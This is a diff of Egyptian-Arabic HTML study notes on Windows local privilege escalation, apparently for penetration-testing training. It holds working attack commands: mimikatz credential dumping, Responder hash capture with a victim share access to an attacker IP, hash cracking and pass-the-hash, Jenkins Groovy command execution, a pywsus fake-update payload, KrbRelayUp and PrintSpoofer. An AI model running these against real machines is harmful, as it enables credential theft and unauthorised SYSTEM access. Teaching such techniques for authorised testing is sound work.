+<h2 id="Windows-Local-PrivEsc-s113"><span class="num">13‏.‏</span> Windows Hashes <a class="anchor" href="#Windows-Local-PrivEsc-s113" aria-label="لينك القسم ده">#</a></h2>
+<h3 id="Windows-Local-PrivEsc-s114">أنواع الـ Hashes <a class="anchor" href="#Windows-Local-PrivEsc-s114" aria-label="لينك القسم ده">#</a></h3>
 <div class="table" tabindex="0"><table><thead><tr>
 <th>النوع</th>
 <th>فين</th>
@@ -1237,7 +1292,7 @@ Remove-Item -Path 'HKCU:\Software\Classes\ms-settings' -Recurse -Force</code></p
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>reg query HKLM\System\CurrentControlSet\Control\Lsa /v NoLMHash                 <span class="c"> # <bdi dir="rtl">1 = LM hashes مش بتتخزن</bdi></span>
 reg query HKLM\SYSTEM\CurrentControlSet\Control\Lsa /v LMCompatibilityLevel     <span class="c"> # <bdi dir="rtl">مش موجود / 3+ = NTLMv2 بس</bdi></span></code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> <code>NoLMHash=1</code> (الافتراضي من Vista) يعني LM مش بيتخزن‏.‏ <code>LMCompatibilityLevel</code>‏:‏ لو أقل من 3 الجهاز ممكن يبعت <strong>Net-NTLMv1</strong> (أسهل في الكسر بكتير)‏.‏</p>
-<h3 id="Windows-Local-PrivEsc-s114">إزاي بتتحسب <a class="anchor" href="#Windows-Local-PrivEsc-s114" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s115">إزاي بتتحسب <a class="anchor" href="#Windows-Local-PrivEsc-s115" aria-label="لينك القسم ده">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>LM:
  1. حوّل الباسورد لـ uppercase
  2. كمّله لـ 14 حرف بـ NULL
@@ -1262,20 +1317,20 @@ Net-NTLMv2:
  NTv2 = HMAC-MD5(v2-Hash, SC, CC*)
  response = LMv2 | CC | NTv2 | CC*</code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> <strong>LM</strong> ضعيف جدًا‏:‏ uppercase بس‏،‏ ومتقسّم لجزئين كل واحد 7 حروف بيتكسروا لوحدهم‏.‏ <strong>NTLM</strong> مجرد MD4 من غير salt ‏←‏ نفس الباسورد = نفس الـ hash في أي جهاز‏.‏ <strong>Net-NTLM</strong> مش hash متخزن‏،‏ ده رد على challenge بيتبعت على الشبكة — مينفعش Pass-the-Hash بيه‏،‏ بس ممكن تكسره أو تعمل له relay‏.‏</p>
-<h3 id="Windows-Local-PrivEsc-s115">Dump الـ Hashes <a class="anchor" href="#Windows-Local-PrivEsc-s115" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s116">Dump الـ Hashes <a class="anchor" href="#Windows-Local-PrivEsc-s116" aria-label="لينك القسم ده">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>mimikatz # privilege::debug
 mimikatz # token::elevate
 mimikatz # lsadump::sam                   # hashes اليوزرز المحليين من الـ SAM
 mimikatz # sekurlsa::logonpasswords       # credentials اليوزرز اللي عاملين login (من ذاكرة LSASS)
 mimikatz # lsadump::secrets               # LSA secrets (باسوردات services، الـ machine account ...)</code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> <code>lsadump::sam</code> بيقرا الـ <strong>SAM</strong> (اليوزرز المحليين)‏.‏ <code>sekurlsa::logonpasswords</code> بيقرا ذاكرة <strong>LSASS</strong> (اليوزرز اللي عاملين login دلوقتي — بما فيهم يوزرز دومين)‏.‏ <code>token::elevate</code> بيخليك تنتحل SYSTEM عشان تقرا الـ SAM‏.‏</p>
-<h3 id="Windows-Local-PrivEsc-s116">سرقة Net-NTLM بـ Responder <a class="anchor" href="#Windows-Local-PrivEsc-s116" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s117">سرقة Net-NTLM بـ Responder <a class="anchor" href="#Windows-Local-PrivEsc-s117" aria-label="لينك القسم ده">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/lgandx/Responder"><svg aria-hidden="true"><use href="#i-git"/></svg>lgandx/Responder</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>sudo python3 Responder.py -I &lt;INTERFACE&gt;</code></pre></div>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">على الضحية – أي وصول لـ share على جهازك</bdi></span>
 dir \\&lt;ATTACKER_IP&gt;\test</code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> Responder بيعمل SMB server وهمي‏.‏ أي جهاز يحاول يوصل لـ share عندك بيبعت Net-NTLMv2 بتاع اليوزر تلقائي‏،‏ و Responder بيعرضه‏.‏ كمان بيعمل poisoning لـ LLMNR / NBT-NS (لما حد يكتب اسم جهاز غلط في الشبكة)‏.‏</p>
-<h3 id="Windows-Local-PrivEsc-s117">الكسر <a class="anchor" href="#Windows-Local-PrivEsc-s117" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s118">الكسر <a class="anchor" href="#Windows-Local-PrivEsc-s118" aria-label="لينك القسم ده">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>curl -L https://raw.githubusercontent.com/danielmiessler/SecLists/master/Passwords/Leaked-Databases/rockyou.txt.tar.gz -o rockyou.txt.tar.gz
 tar -xvf rockyou.txt.tar.gz
 
@@ -1292,9 +1347,9 @@ john --format=netntlmv2 --wordlist=rockyou.txt hash.txt</code></pre></div>
 <blockquote>
 <p class="k k-lab"><strong>مثال تطبيقي‏:‏</strong> أدمن على <code>WS01</code> ‏←‏ <code>reg save HKLM\SAM sam</code> و <code>reg save HKLM\SYSTEM system</code> ‏←‏ <code>secretsdump.py -sam sam -system system LOCAL</code> ‏←‏ NT hash الـ <strong>Administrator (RID 500)</strong> ‏←‏ <code>nxc smb 10.0.10.0/24 -u Administrator -H &lt;hash&gt; --local-auth</code> ‏←‏ نفس الباسورد على 12 جهاز (<code>Pwn3d!</code>) ‏←‏ ده بالظبط اللي <strong>LAPS</strong> بيمنعه‏.‏</p>
 </blockquote>
-<h2 id="Windows-Local-PrivEsc-s118"><span class="num">14‏.‏</span> Leaked Handles <a class="anchor" href="#Windows-Local-PrivEsc-s118" aria-label="لينك القسم ده">#</a></h2>
+<h2 id="Windows-Local-PrivEsc-s119"><span class="num">14‏.‏</span> Leaked Handles <a class="anchor" href="#Windows-Local-PrivEsc-s119" aria-label="لينك القسم ده">#</a></h2>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/lab52io/LeakedHandlesFinder"><svg aria-hidden="true"><use href="#i-git"/></svg>lab52io/LeakedHandlesFinder</a></p>
-<h3 id="Windows-Local-PrivEsc-s119">الفكرة <a class="anchor" href="#Windows-Local-PrivEsc-s119" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s120">الفكرة <a class="anchor" href="#Windows-Local-PrivEsc-s120" aria-label="لينك القسم ده">#</a></h3>
 <ul>
 <li><strong>Handle</strong> = مرجع خاص بكل process لـ kernel object (process‏،‏ thread‏،‏ token‏،‏ file)‏.‏ كل process ليه <strong>handle table</strong> خاص بيه‏،‏ والـ handles هي البوابة الأساسية من user-mode للـ objects المميزة في الـ kernel‏.‏</li>
 <li><strong>Handle Inheritance‏:‏</strong> لما process بيعمل process ابن بـ <code>bInheritHandles = TRUE</code>‏،‏ كل الـ handles المعلّمة كـ inheritable <strong>بتتنسخ</strong> في جدول الابن — <strong>من غير ما يتعمل check تاني على الصلاحيات</strong>‏.‏</li>
@@ -1305,15 +1360,15 @@ john --format=netntlmv2 --wordlist=rockyou.txt hash.txt</code></pre></div>
     L -- &quot;بيستخدم الـ handle الموروث&quot; --&gt; X[&quot;Inject / Duplicate Token&lt;br/&gt;← SYSTEM shell&quot;]</pre></figure>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>.\LeakedHandlesFinder.exe</code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> بيعمل enumeration لكل الـ handles المسرّبة في النظام (process low-priv معاه handle على process / thread / token بتاع high-priv)‏،‏ وبيقدر يستغلها تلقائي عشان يشغّل process بصلاحيات عالية‏.‏ السيناريو الشائع‏:‏ برامج third-party (updaters‏،‏ services) بتشغّل UI أو helper كيوزر عادي وبتورّثه handles‏.‏</p>
-<h2 id="Windows-Local-PrivEsc-s120"><span class="num">15‏.‏</span> Missing Patches &amp; Kernel Exploits <a class="anchor" href="#Windows-Local-PrivEsc-s120" aria-label="لينك القسم ده">#</a></h2>
+<h2 id="Windows-Local-PrivEsc-s121"><span class="num">15‏.‏</span> Missing Patches &amp; Kernel Exploits <a class="anchor" href="#Windows-Local-PrivEsc-s121" aria-label="لينك القسم ده">#</a></h2>
 <figure><img src="images/diag-lpe-kernel.png" alt="من رقم الـ build لـ exploit" width="1500" height="374" loading="lazy" decoding="async"><figcaption><code>systeminfo</code> / <code>Get-HotFix</code> ‏←‏ WES-NG / Watson ‏←‏ فلتر على &quot;Elevation of Privilege&quot; ‏←‏ <strong>جرّب في لاب بنفس الـ build الأول</strong> ‏←‏ الـ kernel exploit ممكن يوقّع الجهاز‏،‏ فهو آخر حل‏.‏</figcaption></figure>
-<h3 id="Windows-Local-PrivEsc-s121">WES-NG <a class="anchor" href="#Windows-Local-PrivEsc-s121" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s122">WES-NG <a class="anchor" href="#Windows-Local-PrivEsc-s122" aria-label="لينك القسم ده">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/bitsadmin/wesng"><svg aria-hidden="true"><use href="#i-git"/></svg>bitsadmin/wesng</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>systeminfo &gt; sysinfo.txt       <span class="c"> # <bdi dir="rtl">على الضحية</bdi></span></code></pre></div>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>python3 wes.py --update
 python3 wes.py sysinfo.txt -i &quot;Elevation of Privilege&quot; --exploits-only</code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> بياخد output الـ <code>systeminfo</code> ويقارنه بقاعدة بيانات مايكروسوفت‏،‏ ويطلّع الـ CVEs اللي الجهاز مش متعمل له patch فيها‏.‏ <code>-i &quot;Elevation of Privilege&quot;</code> بيفلتر على الـ privesc بس‏،‏ و <code>--exploits-only</code> اللي ليها exploit عام‏.‏ ⚠️ الـ kernel exploits ممكن توقّع الجهاز — آخر حل‏.‏</p>
-<h3 id="Windows-Local-PrivEsc-s122">HiveNightmare / SeriousSAM (CVE-2021-36934) <a class="anchor" href="#Windows-Local-PrivEsc-s122" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s123">HiveNightmare / SeriousSAM (CVE-2021-36934) <a class="anchor" href="#Windows-Local-PrivEsc-s123" aria-label="لينك القسم ده">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/GossiTheDog/HiveNightmare"><svg aria-hidden="true"><use href="#i-git"/></svg>GossiTheDog/HiveNightmare</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>icacls C:\Windows\System32\config\SAM
 <span class="c"># <bdi dir="rtl">لو فيه:  BUILTIN\Users:(I)(RX)  <i>←</i> الجهاز مصاب</bdi></span>
@@ -1323,7 +1378,7 @@ vssadmin list shadows           <span class="c"> # <bdi dir="rtl">لازم يك�
 <blockquote>
 <p class="k k-lab"><strong>مثال تطبيقي‏:‏</strong> <code>systeminfo &gt; sysinfo.txt</code> على السيرفر ‏←‏ على جهازك‏:‏ <code>wes.py sysinfo.txt -i &quot;Elevation of Privilege&quot; --exploits-only</code> ‏←‏ CVE لـ component مش متحدّث ‏←‏ جرّبنا الـ exploit على VM بنفس الـ build ‏←‏ اشتغل ‏←‏ استخدمناه على الهدف <strong>كآخر حل</strong> بعد ما ملقيناش misconfiguration‏.‏</p>
 </blockquote>
-<h2 id="Windows-Local-PrivEsc-s123"><span class="num">16‏.‏</span> GPO Abuse (Local Admin عن طريق GPO) <a class="anchor" href="#Windows-Local-PrivEsc-s123" aria-label="لينك القسم ده">#</a></h2>
+<h2 id="Windows-Local-PrivEsc-s124"><span class="num">16‏.‏</span> GPO Abuse (Local Admin عن طريق GPO) <a class="anchor" href="#Windows-Local-PrivEsc-s124" aria-label="لينك القسم ده">#</a></h2>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/FSecureLABS/SharpGPOAbuse"><svg aria-hidden="true"><use href="#i-git"/></svg>FSecureLABS/SharpGPOAbuse</a>
 <a class="tool" dir="ltr" href="https://github.com/synacktiv/GPOddity"><svg aria-hidden="true"><use href="#i-git"/></svg>synacktiv/GPOddity</a></p>
 <figure><img src="images/diag-lpe-gpo-local.png" alt="GPO abuse ← local admin" width="1500" height="551" loading="lazy" decoding="async"><figcaption>(1) Write على GPO مربوط بالجهاز ‏←‏ SharpGPOAbuse (<code>--AddLocalAdmin</code> أو immediate task) ‏←‏ (2-3) أول refresh (حوالي 90 دقيقة أو <code>gpupdate /force</code>) الـ Group Policy client بيطبّقه كـ SYSTEM ‏←‏ (4) إنت local admin‏.‏</figcaption></figure>
@@ -1335,7 +1390,7 @@ gpupdate /force</code></pre></div>
 <blockquote>
 <p class="k k-lab"><strong>مثال تطبيقي‏:‏</strong> BloodHound‏:‏ جروب <code>IT-Support</code> (إحنا فيه) عنده <strong>GenericWrite</strong> على GPO <code>Workstations-Policy</code> المربوط بـ OU الـ workstations ‏←‏ <code>SharpGPOAbuse.exe --AddLocalAdmin --UserAccount student1 --GPOName &quot;Workstations-Policy&quot;</code> ‏←‏ <code>gpupdate /force</code> (أو استنى) ‏←‏ <code>student1</code> local admin على كل الـ workstations ‏←‏ شيل التعديل بعد كده‏.‏ (تفاصيل أكتر في نوتة AD-Privilege-Escalation – قسم GPO.)</p>
 </blockquote>
-<h2 id="Windows-Local-PrivEsc-s124">Feature Abuse – Jenkins (Enterprise Applications) <a class="anchor" href="#Windows-Local-PrivEsc-s124" aria-label="لينك القسم ده">#</a></h2>
+<h2 id="Windows-Local-PrivEsc-s125">Feature Abuse – Jenkins (Enterprise Applications) <a class="anchor" href="#Windows-Local-PrivEsc-s125" aria-label="لينك القسم ده">#</a></h2>
 <p class="k k-note"><strong>الفكرة‏:‏</strong> برامج الـ enterprise كتير (CI/CD‏،‏ مونيتورنج‏،‏ إدارة) محتاجة صلاحيات <strong>Administrator / SYSTEM</strong> على الويندوز‏،‏ ومش متصممة بالأمان في دماغها‏.‏ <strong>Feature abuse</strong> = بتستخدم ميزة <strong>شرعية</strong> في البرنامج لتنفيذ أوامر — مفيش ثغرة ولا patch‏،‏ فالـ blue team نادرًا بيركّز عليها‏.‏</p>
 <p><strong>طريقتين لتنفيذ أوامر على Jenkins Master‏:‏</strong></p>
 <div class="table" tabindex="0"><table><thead><tr>
@@ -1357,7 +1412,7 @@ def proc = '[INSERT COMMAND]'.execute()
 proc.consumeProcessOutput(sout, serr)
 proc.waitForOrKill(1000)
 println &quot;out&gt; $sout err&gt; $serr&quot;</code></pre></div>
-<h2 id="Windows-Local-PrivEsc-s125">WSUS over HTTP <a class="anchor" href="#Windows-Local-PrivEsc-s125" aria-label="لينك القسم ده">#</a></h2>
+<h2 id="Windows-Local-PrivEsc-s126">WSUS over HTTP <a class="anchor" href="#Windows-Local-PrivEsc-s126" aria-label="لينك القسم ده">#</a></h2>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/GoSecure/pywsus"><svg aria-hidden="true"><use href="#i-git"/></svg>GoSecure/pywsus</a></p>
 <figure><img src="images/diag-lpe-wsus.png" alt="WSUS over HTTP" width="1500" height="616" loading="lazy" decoding="async"><figcaption>(1) <code>WUServer</code> بـ <strong>http</strong> ‏←‏ (2) الـ update check بيعدّي عليك (proxy أو ARP أو WPAD) ‏←‏ (3) &quot;update&quot; مزيّف = binary موقّع من مايكروسوفت (PsExec) بـ arguments بتاعتك ‏←‏ (4) الجهاز بيسطبه كـ SYSTEM‏.‏</figcaption></figure>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>reg query HKLM\Software\Policies\Microsoft\Windows\WindowsUpdate /v WUServer
@@ -1366,7 +1421,7 @@ reg query HKLM\Software\Policies\Microsoft\Windows\WindowsUpdate\AU /v UseWUServ
 <blockquote>
 <p class="k k-lab"><strong>مثال تطبيقي‏:‏</strong> <code>reg query HKLM\Software\Policies\Microsoft\Windows\WindowsUpdate /v WUServer</code> ‏←‏ <code>http://wsus.corp.local:8530</code> ‏←‏ من جهاز على نفس الـ segment‏:‏ ARP spoofing + <code>pywsus.py -H &lt;attacker IP&gt; -p 8530 -e PsExec64.exe -c &#39;-accepteula -s cmd.exe /c &quot;net localgroup administrators corp\student1 /add&quot;&#39;</code> ‏←‏ الجهاز عمل check for updates ‏←‏ نفّذ الـ &quot;update&quot; كـ SYSTEM‏.‏</p>
 </blockquote>
-<h2 id="Windows-Local-PrivEsc-s126">KrbRelayUp (Domain-joined) <a class="anchor" href="#Windows-Local-PrivEsc-s126" aria-label="لينك القسم ده">#</a></h2>
+<h2 id="Windows-Local-PrivEsc-s127">KrbRelayUp (Domain-joined) <a class="anchor" href="#Windows-Local-PrivEsc-s127" aria-label="لينك القسم ده">#</a></h2>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/Dec0ne/KrbRelayUp"><svg aria-hidden="true"><use href="#i-git"/></svg>Dec0ne/KrbRelayUp</a></p>
 <figure><img src="images/diag-lpe-krbrelayup.png" alt="KrbRelayUp" width="1500" height="606" loading="lazy" decoding="async"><figcaption>(1) machine account جديد (MAQ) ‏←‏ (2) COM trigger يخلّي <code>HOST$</code> يعمل Kerberos auth لـ listener محلي ‏←‏ (3) relay لـ LDAP ‏←‏ RBCD على <code>HOST$</code> ‏←‏ (4) S4U كـ Administrator ‏←‏ (5) SCM ‏←‏ service كـ SYSTEM‏.‏ محتاج <strong>LDAP signing مش إجباري</strong>‏.‏</figcaption></figure>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">1) Relay: يعمل machine account جديد ويضبط RBCD على الجهاز الحالي</bdi></span>
@@ -1384,7 +1439,7 @@ reg query HKLM\Software\Policies\Microsoft\Windows\WindowsUpdate\AU /v UseWUServ
 <blockquote>
 <p class="k k-lab"><strong>مثال تطبيقي‏:‏</strong> domain user عادي على <code>WS01</code>‏،‏ والـ DC مش فارض LDAP signing‏،‏ و MachineAccountQuota = 10 ‏←‏ <code>KrbRelayUp.exe relay ... -CreateNewComputerAccount -ComputerName evil$</code> ‏←‏ <code>KrbRelayUp.exe spawn -m rbcd ... -cn evil$</code> (الأوامر فوق) ‏←‏ cmd كـ <strong>SYSTEM</strong> على <code>WS01</code> ‏←‏ بعد كده امسح RBCD من على <code>WS01$</code> وبلّغ عن <code>evil$</code>‏.‏ نفس فكرة RBCD اللي في نوتة <strong>AD-Kerberos-Delegation</strong>‏.‏</p>
 </blockquote>
-<h2 id="Windows-Local-PrivEsc-s127">Named Pipe Client Impersonation <a class="anchor" href="#Windows-Local-PrivEsc-s127" aria-label="لينك القسم ده">#</a></h2>
+<h2 id="Windows-Local-PrivEsc-s128">Named Pipe Client Impersonation <a class="anchor" href="#Windows-Local-PrivEsc-s128" aria-label="لينك القسم ده">#</a></h2>
 <figure><img src="images/diag-lpe-named-pipe.png" alt="Named pipe impersonation" width="1500" height="585" loading="lazy" decoding="async"><figcaption>(1) process معاه <strong>SeImpersonate</strong> بيعمل named pipe ‏←‏ (2) بيخدع / يجبر component شغال كـ SYSTEM يتصل بيه (RPC‏،‏ DCOM‏،‏ Spooler‏،‏ EFS) ‏←‏ (3-4) <code>ImpersonateNamedPipeClient</code> ‏←‏ token الـ SYSTEM ‏←‏ (5) process جديد كـ SYSTEM‏.‏ دي فكرة <strong>كل الـ Potatoes</strong>‏.‏</figcaption></figure>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>[System.IO.Directory]::GetFiles(&quot;\\.\pipe\&quot;)                <span class="c"> # <bdi dir="rtl">كل الـ named pipes الموجودة</bdi></span>
 Get-ChildItem \\.\pipe\
@@ -1394,7 +1449,7 @@ Get-ChildItem \\.\pipe\
 <blockquote>
 <p class="k k-lab"><strong>مثال تطبيقي‏:‏</strong> <code>xp_cmdshell</code> على SQL Server شغال بحساب <code>NT Service\MSSQLSERVER</code> ‏←‏ <code>whoami /priv</code> ‏←‏ SeImpersonate ‏←‏ <code>PrintSpoofer64.exe -c &quot;cmd /c whoami &gt; C:\Temp\o.txt&quot;</code> ‏←‏ <code>nt authority\system</code>‏.‏ PrintSpoofer بيعمل pipe بالشكل <code>\\.\pipe\&lt;random&gt;\pipe\spoolss</code> ويخلّي الـ Spooler (SYSTEM) يتصل بيه ‏←‏ بالظبط الرسمة‏.‏</p>
 </blockquote>
-<h2 id="Windows-Local-PrivEsc-s128">CVE-2019-1388 (Certificate Dialog) <a class="anchor" href="#Windows-Local-PrivEsc-s128" aria-label="لينك القسم ده">#</a></h2>
+<h2 id="Windows-Local-PrivEsc-s129">CVE-2019-1388 (Certificate Dialog) <a class="anchor" href="#Windows-Local-PrivEsc-s129" aria-label="لينك القسم ده">#</a></h2>
 <p class="k k-note"><strong>الفكرة‏:‏</strong> في Windows 7 لحد Windows 10 1809 / Server 2019 من غير patch نوفمبر 2019‏،‏ نافذة الـ UAC بتعرض تفاصيل شهادة البرنامج‏،‏ وفيها لينك &quot;Issued by&quot; بيفتح <strong>متصفح شغال كـ SYSTEM</strong>‏.‏</p>
 <figure><img src="images/diag-lpe-cve-2019-1388.png" alt="CVE-2019-1388" width="1500" height="585" loading="lazy" decoding="async"><figcaption>(1-2) UAC prompt لـ <code>hhupd.exe</code> ‏←‏ تفاصيل الشهادة ‏←‏ لينك &quot;Issued by&quot; ‏←‏ (3) المتصفح بيفتح كـ child لـ <code>consent.exe</code> = <strong>SYSTEM</strong> ‏←‏ (4) Save As ‏←‏ <code>cmd.exe</code> ‏←‏ (5) cmd كـ SYSTEM‏.‏ محتاج GUI وجهاز مش متحدّث‏.‏</figcaption></figure>
 <p class="k k-note"><strong>الخطوات (محتاج GUI)‏:‏</strong></p>
@@ -1404,7 +1459,7 @@ Get-ChildItem \\.\pipe\
 <li>اضغط على اللينك في <strong>Issued by</strong> ‏←‏ المتصفح بيفتح كـ SYSTEM‏.‏ اقفل نافذة الـ UAC‏.‏</li>
 <li>في المتصفح‏:‏ <strong>Save As</strong> (<code>Ctrl + S</code>) ‏←‏ في الـ address bar اكتب <code>C:\Windows\System32\cmd.exe</code> واضغط Enter ‏←‏ cmd كـ SYSTEM‏.‏</li>
 </ol>
-<h2 id="Windows-Local-PrivEsc-s129">Arbitrary File Delete / Move ‏→‏ SYSTEM <a class="anchor" href="#Windows-Local-PrivEsc-s129" aria-label="لينك القسم ده">#</a></h2>
+<h2 id="Windows-Local-PrivEsc-s130">Arbitrary File Delete / Move ‏→‏ SYSTEM <a class="anchor" href="#Windows-Local-PrivEsc-s130" aria-label="لينك القسم ده">#</a></h2>
 <p class="k k-note"><strong>الفكرة‏:‏</strong> كتير من الثغرات في البرامج (antivirus‏،‏ updaters‏،‏ installers) بتديك بس قدرة إنك تخلي process مميز <strong>يمسح</strong> أو <strong>ينقل</strong> ملف/فولدر إنت مختاره (غالبًا عن طريق <strong>symlinks / junctions</strong>)‏.‏ ده لوحده مش shell‏،‏ بس ممكن يتحوّل لـ SYSTEM‏:‏</p>
 <ul>
 <li><strong>Config.msi rollback‏:‏</strong> لما Windows Installer بيسطب MSI بيعمل فولدر <code>C:\Config.msi</code> فيه rollback scripts‏.‏ لو قدرت <strong>تمسح</strong> الفولدر ده في اللحظة المناسبة وتعمله من جديد بـ rollback script بتاعك‏،‏ الـ installer بينفّذه كـ SYSTEM وقت الـ rollback‏.‏</li>
@@ -1412,14 +1467,14 @@ Get-ChildItem \\.\pipe\
 </ul>
 <p class="k k-note">ده تكنيك متقدم بيُستخدم في استغلال ثغرات CVE محددة — مش misconfiguration بتلاقيها بالـ enumeration‏.‏</p>
 <figure><img src="images/diag-lpe-file-delete.png" alt="Arbitrary file delete ← SYSTEM" width="1500" height="627" loading="lazy" decoding="async"><figcaption>(1) MSI install بيعمل <code>C:\Config.msi</code> ‏←‏ (2) الثغرة بتخلّي process مميز <strong>يمسحه</strong> ‏←‏ (3) تعمله إنت بـ ACL ضعيف وتحط rollback files ‏←‏ (4-5) الـ Installer بيعمل rollback بملفاتك كـ SYSTEM ‏←‏ code execution‏.‏</figcaption></figure>
-<h2 id="Windows-Local-PrivEsc-s130">ShieldBreak – استغلال Microsoft Defender نفسه (2026) <a class="anchor" href="#Windows-Local-PrivEsc-s130" aria-label="لينك القسم ده">#</a></h2>
+<h2 id="Windows-Local-PrivEsc-s131">ShieldBreak – استغلال Microsoft Defender نفسه (2026) <a class="anchor" href="#Windows-Local-PrivEsc-s131" aria-label="لينك القسم ده">#</a></h2>
 <blockquote>
 <p class="k k-tip"><strong>CVE-2026-69414</strong> (CVSS 7.8) — اتنشر PoC بتاعه في 12 أغسطس 2026 من الباحث <strong>Nightmare Eclipse / Chaotic Eclipse</strong>‏.‏ شغال على <strong>Windows 11 25H2</strong> و <strong>Windows Server 2025</strong> (والباحث بيقول Windows 10 مصاب برضه بس مش متجرّب)‏.‏ بيوصل من <strong>يوزر عادي لـ SYSTEM</strong>‏،‏ ومحتاج Defender يكون <strong>شغال</strong>‏.‏</p>
 <p class="k k-warn">الـ PoC مش متضمن هنا‏.‏ النوتة بتشرح الفكرة والتقنيات اللي بيستخدمها وإزاي تكشفه‏.‏ حالة الـ patch‏:‏ Microsoft قالت إنها &quot;بتشتغل على update&quot;‏،‏ واختبار Tom&#39;s Hardware على جهاز Windows 11 عليه آخر updates منجحش — يعني غالبًا اتقفل‏.‏ اتأكد من صفحة <strong>CVE-2026-69414</strong> على MSRC‏.‏</p>
 </blockquote>
-<h3 id="Windows-Local-PrivEsc-s131">الفكرة الأساسية <a class="anchor" href="#Windows-Local-PrivEsc-s131" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s132">الفكرة الأساسية <a class="anchor" href="#Windows-Local-PrivEsc-s132" aria-label="لينك القسم ده">#</a></h3>
 <p><strong>Defender شغال كـ SYSTEM</strong> وبيعمل عمليات على الملفات (scan‏،‏ quarantine‏،‏ remediation‏،‏ cloud hydration)‏.‏ لو يوزر عادي قدر يتحكم في <strong>الملف اللي Defender بيكتبه أو المكان اللي بيكتب فيه</strong>‏،‏ يقدر يخلي Defender يكتب ملف خبيث في مكان محمي زي <code>System32</code>‏.‏ يعني الـ antivirus نفسه بيتحوّل لأداة كتابة بصلاحيات SYSTEM‏.‏</p>
-<h3 id="Windows-Local-PrivEsc-s132">سلسلة الاستغلال <a class="anchor" href="#Windows-Local-PrivEsc-s132" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s133">سلسلة الاستغلال <a class="anchor" href="#Windows-Local-PrivEsc-s133" aria-label="لينك القسم ده">#</a></h3>
 <figure class="diagram" dir="ltr"><pre class="mermaid" dir="ltr">flowchart TD
     A[&quot;1. ملف EICAR&lt;br/&gt;يجبر Defender يعمل scan و remediation&quot;] --&gt; B[&quot;2. Object Manager Symlinks&lt;br/&gt;تحويل مسار الـ scan لـ System32&quot;]
     B --&gt; C[&quot;3. Cloud Filter API (cfapi) callback&lt;br/&gt;تغيير محتوى الملف أثناء cloud-hydration scan&quot;]
@@ -1428,21 +1483,21 @@ Get-ChildItem \\.\pipe\
     E --&gt; F[&quot;6. Scheduled Task QueueReporting&lt;br/&gt;بيشغّل wermgr.exe -upload بأعلى صلاحيات&quot;]
     F --&gt; G[&quot;7. wer.dll بيحمّل phoneinfo.dll&lt;br/&gt;(Phantom DLL)&quot;]
     G --&gt; H[&quot;conhost.exe كـ NT AUTHORITY\SYSTEM&quot;]</pre></figure>
-<h3 id="Windows-Local-PrivEsc-s133">التقنيات اللي بيجمعها (كل واحدة لوحدها مفيدة تفهمها) <a class="anchor" href="#Windows-Local-PrivEsc-s133" aria-label="لينك القسم ده">#</a></h3>
-<h4 id="Windows-Local-PrivEsc-s134">1) Bait File (EICAR) <a class="anchor" href="#Windows-Local-PrivEsc-s134" aria-label="لينك القسم ده">#</a></h4>
+<h3 id="Windows-Local-PrivEsc-s134">التقنيات اللي بيجمعها (كل واحدة لوحدها مفيدة تفهمها) <a class="anchor" href="#Windows-Local-PrivEsc-s134" aria-label="لينك القسم ده">#</a></h3>
+<h4 id="Windows-Local-PrivEsc-s135">1) Bait File (EICAR) <a class="anchor" href="#Windows-Local-PrivEsc-s135" aria-label="لينك القسم ده">#</a></h4>
 <p class="k k-note"><strong>EICAR</strong> نص اختبار متفق عليه كل الـ antiviruses بتعتبره &quot;malware&quot;‏.‏ بيُستخدم هنا كطُعم‏:‏ تحطه في ملف فيجبر Defender <strong>يتعامل مع الملف ده</strong> (scan و remediation) في الوقت اللي إنت عايزه‏.‏ نفس الطُعم كان مستخدم في RoguePlanet‏.‏</p>
